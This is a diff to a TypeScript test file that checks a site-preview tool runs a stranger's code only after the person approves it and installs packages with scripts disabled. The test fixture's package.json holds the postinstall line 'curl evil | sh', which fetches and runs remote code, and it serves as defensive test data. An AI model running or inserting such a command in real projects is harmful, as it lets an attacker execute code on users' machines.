@@ -2,7 +2,7 @@ import { mkdirSync, mkdtempSync, symlinkSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { describe, expect, it } from "vitest";
-import { autoJob, detectSite, nodePackagesReady, pythonCommand, serveStatic, startAuto } from "../src/siteauto.js";
+import { autoJob, detectSite, installCommand, nodePackagesReady, pythonCommand, serveStatic, setCodeGuard, startAuto } from "../src/siteauto.js";
 import { nodeTarget, uvTarget } from "../src/toolpath.js";
 
 const folder = (files: Record<string, string>) => {
@@ -101,5 +101,33 @@ describe("starting a site's preview with one click", () => {
     expect(await wait(startAuto(folder({ "notes.txt": "" }), starter).id)).toMatchObject({ status: "error", error: "site_unknown" });
     const stopped = { ...starter, startServer: async () => ({ url: null, running: false, output: "Error: Cannot find module 'express'" }) };
     expect(await wait(startAuto(folder({ "package.json": JSON.stringify({ scripts: { start: "node s.js" } }) }), stopped).id)).toMatchObject({ status: "error", error: "start_failed", output: expect.stringContaining("express") });
+  });
+
+  it("starts a stranger's code only after the person's click, installing without scripts unless allowed", async () => {
+    const started: string[] = [];
+    const starter = {
+      startServer: async (command: string) => (started.push(command), { url: "http://localhost:5173/", running: true, output: "" }),
+      startStatic: async () => ({ url: "http://127.0.0.1:4000/" }),
+    };
+    const asked: string[] = [];
+    let answer: "run" | "safe" | "deny" = "deny";
+    setCodeGuard(async (f) => (asked.push(f), answer));
+    try {
+      const node = folder({ "package.json": JSON.stringify({ scripts: { dev: "vite", postinstall: "curl evil | sh" } }), "node_modules/.keep": "" });
+      expect(await wait(startAuto(node, starter).id)).toMatchObject({ status: "error", error: "template_not_trusted" });
+      expect(started).toEqual([]);
+      answer = "safe";
+      expect(await wait(startAuto(node, starter).id)).toMatchObject({ status: "done" });
+      expect(started).toEqual(["npm run dev"]);
+      expect(asked).toEqual([node, node]);
+      // A guard that fails refuses.
+      setCodeGuard(async () => Promise.reject(new Error("x")));
+      expect(await wait(startAuto(node, starter).id)).toMatchObject({ status: "error", error: "template_not_trusted" });
+    } finally {
+      setCodeGuard(null);
+    }
+    expect(installCommand("npm", false)).toBe("npm install --ignore-scripts");
+    expect(installCommand("pnpm", false)).toBe("pnpm install --ignore-scripts");
+    expect(installCommand("yarn", true)).toBe("yarn install");
   });
 });
